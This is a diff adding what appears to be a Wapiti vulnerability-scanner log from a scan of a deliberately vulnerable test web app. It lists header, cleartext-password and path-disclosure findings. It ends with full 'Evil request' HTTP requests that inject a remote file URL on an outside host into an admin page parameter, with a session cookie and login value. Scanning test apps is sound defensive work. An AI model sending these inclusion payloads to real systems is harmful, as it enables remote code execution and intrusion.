@@ -1,0 +1,69 @@
+
+     __    __            _ _   _ _____
+    / / /\ \ \__ _ _ __ (_) |_(_)___ /
+    \ \/  \/ / _` | '_ \| | __| | |_ \
+     \  /\  / (_| | |_) | | |_| |___) |
+      \/  \/ \__,_| .__/|_|\__|_|____/
+                  |_|                 
+Wapiti 3.2.10 (wapiti-scanner.github.io)
+Host wackopicko serves HTTP content without redirecting to HTTPS.
+CSP is not set for URL: http://wackopicko/
+Potential full path disclosure in http://wackopicko/: /users/home.php
+Potential full path disclosure in http://wackopicko/: /users/logout.php
+Potential full path disclosure in http://wackopicko/: /users/register.php
+Potential full path disclosure in http://wackopicko/: /users/sample.php
+X-Frame-Options is not set on http://wackopicko/
+X-Content-Type-Options is not set on http://wackopicko/
+Sensitive data (GET parameters) was sent over an unencrypted HTTP connection to http://wackopicko/pictures/search.php?query=default&x=1&y=1. The server did not enforce HTTPS.
+Cleartext transmission of sensitive information: Password field 'password' is sent over unencrypted connections from URL http://wackopicko/users/register.php
+Cleartext transmission of sensitive information: Password field 'againpass' is sent over unencrypted connections from URL http://wackopicko/users/register.php
+Sensitive data (POST data) was sent over an unencrypted HTTP connection to http://wackopicko/guestbook.php. The server did not enforce HTTPS.
+Potential full path disclosure in http://wackopicko/guestbook.php: /users/login.php
+Sensitive data (GET parameters) was sent over an unencrypted HTTP connection to http://wackopicko/pictures/view.php?picid=11. The server redirected, but not to an HTTPS URL, leaving the initial data and the redirection exposed.
+Sensitive data (POST data) was sent over an unencrypted HTTP connection to http://wackopicko/users/register.php. The server redirected, but not to an HTTPS URL, leaving the initial data and the redirection exposed.
+Cleartext transmission of sensitive information: Password field 'password' is sent over unencrypted connections from URL http://wackopicko/passcheck.php
+Cleartext transmission of sensitive information: Password field 'password' is sent over unencrypted connections from URL http://wackopicko/users/login.php
+Potential full path disclosure in http://wackopicko/passcheck.php: /etc/dictionaries-common/words
+Cleartext transmission of sensitive information: Password field 'password' is sent over unencrypted connections from URL http://wackopicko/admin/index.php?page=login
+Potential full path disclosure in http://wackopicko/users/home.php: /users/similar.php
+Potential full path disclosure in http://wackopicko/users/home.php: /users/view.php
+[*] Saving scan state, please wait...
+This scan has been saved in the file /root/.wapiti/scans/wackopicko_folder_32ee6a57.db
+[*] Wapiti found 89 URLs and forms during the scan
+
+[*] Launching module ssl
+sslscan is not installed or not found in PATH, module will be skipped
+
+[*] Launching module file
+---
+Possible require_once() vulnerability in http://wackopicko/admin/index.php via injection in the parameter page
+Constraints: suffix
+Evil request:
+    GET /admin/index.php?page=https%3A%2F%2Fwapiti3.ovh%2F%2Fe.php HTTP/1.1
+    host: wackopicko
+    connection: keep-alive
+    user-agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0
+    accept-language: en-US
+    accept-encoding: gzip, deflate, br
+    accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8
+    cookie: PHPSESSID=rgu190rmo29hnk4qvs5n7mhqa3
+---
+---
+Possible require_once() vulnerability in http://wackopicko/admin/index.php via injection in the parameter page
+Constraints: suffix
+Evil request:
+    POST /admin/index.php?page=https%3A%2F%2Fwapiti3.ovh%2F%2Fe.php HTTP/1.1
+    host: wackopicko
+    connection: keep-alive
+    user-agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0
+    accept-language: en-US
+    accept-encoding: gzip, deflate, br
+    accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8
+    cookie: PHPSESSID=rgu190rmo29hnk4qvs5n7mhqa3
+    content-type: application/x-www-form-urlencoded
+    referer: http://wackopicko/admin/index.php?page=login
+    content-length: 35
+    Content-Type: application/x-www-form-urlencoded
+
+    adminname=default&password=Letm3in_
+---
